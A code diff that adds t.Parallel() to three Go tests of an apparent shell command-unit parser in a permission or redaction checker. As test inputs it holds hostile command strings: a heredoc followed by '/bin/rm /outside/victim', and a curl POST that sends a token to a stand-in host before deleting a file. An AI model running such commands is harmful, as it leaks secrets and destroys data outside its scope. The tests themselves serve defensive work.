@@ -39,6 +39,7 @@ func unitsWrite(t *testing.T, i Input, name, body string) {
 }
 
 func TestCommandUnitsScriptLine(t *testing.T) {
+	t.Parallel()
 	i, _ := scriptPane(t)
 	if e := os.Mkdir(filepath.Join(i.Cwd, "sub"), 0700); e != nil {
 		t.Fatal(e)
@@ -78,6 +79,7 @@ func TestCommandUnitsScriptLine(t *testing.T) {
 }
 
 func TestCommandUnitsHeredocAndNewline(t *testing.T) {
+	t.Parallel()
 	i, _ := scriptPane(t)
 	p := unitsDecision(t, i, "cat <<EOF\nline1\nline2\nEOF\n/bin/rm /outside/victim")
 	u := p.Origin.CommandUnits
@@ -97,6 +99,7 @@ func TestCommandUnitsHeredocAndNewline(t *testing.T) {
 }
 
 func TestCommandUnitsRedaction(t *testing.T) {
+	t.Parallel()
 	i, _ := scriptPane(t)
 	p := unitsDecision(t, i, "TOKEN=abc curl -X POST https://x.example/send && /bin/rm /outside/victim")
 	u := p.Origin.CommandUnits
